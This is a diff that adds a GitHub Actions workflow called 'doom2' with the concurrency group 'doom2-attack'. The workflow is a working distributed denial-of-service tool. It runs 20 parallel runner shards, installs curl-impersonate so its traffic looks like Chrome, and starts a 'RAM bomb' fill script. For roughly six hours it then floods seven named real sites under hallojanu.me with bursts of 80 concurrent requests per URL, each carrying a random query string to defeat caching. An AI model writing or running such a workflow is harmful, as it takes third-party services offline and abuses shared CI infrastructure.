@@ -1,0 +1,55 @@
+name: doom2
+
+on:
+  workflow_dispatch:
+
+concurrency:
+  group: doom2-attack
+  cancel-in-progress: true
+
+jobs:
+  melt:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        shard: [21, 22, 23, 24, 25, 26, 27, 28, 29, 30, 31, 32, 33, 34, 35, 36, 37, 38, 39, 40]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: setup curl-impersonate
+        run: |
+          set +e
+          sudo apt-get install -y -q libnss3 nss-plugin-pem ca-certificates >/dev/null 2>&1
+          curl -sL https://github.com/lwthiker/curl-impersonate/releases/download/v0.6.1/curl-impersonate-v0.6.1.x86_64-linux-gnu.tar.gz -o ci.tar.gz
+          tar xzf ci.tar.gz
+          WRAP=$(find . -maxdepth 3 -name 'curl_chrome116' -type f | head -1)
+          chmod +x "$WRAP" 2>/dev/null
+          if [ ! -x "$WRAP" ]; then WRAP=curl; fi
+          echo "WRAP=$WRAP" >> "$GITHUB_ENV"
+          exit 0
+      - name: RAM bomb + SSR burn all 7
+        run: |
+          set +e
+          ulimit -n 65535
+          sleep $((RANDOM % 45))
+          node fill.mjs -c 100 -z 21000 > fill.log 2>&1 &
+          FILLPID=$!
+          echo "fill started pid $FILLPID wrap=$WRAP"
+          URLS="https://sampaimana.hallojanu.me/api/cases https://sampaimana.hallojanu.me/ https://hallojanu.me/api/projects https://hallojanu.me/ https://gamblerisk.hallojanu.me/ https://tapakgeo.hallojanu.me/ https://ascard.hallojanu.me/"
+          END=$((SECONDS + 21000))
+          while [ $SECONDS -lt $END ]; do
+            for u in $URLS; do
+              seq 80 | xargs -P 80 -I{} "$WRAP" "$u?x=${RANDOM}${{ matrix.shard }}{}" -o /dev/null -s --max-time 25 &
+            done
+            wait
+            echo "[ssr cycle done shard ${{ matrix.shard }}]"
+          done
+          kill $FILLPID 2>/dev/null
+          echo "=== fill.log tail ==="
+          tail -5 fill.log 2>/dev/null
+          exit 0
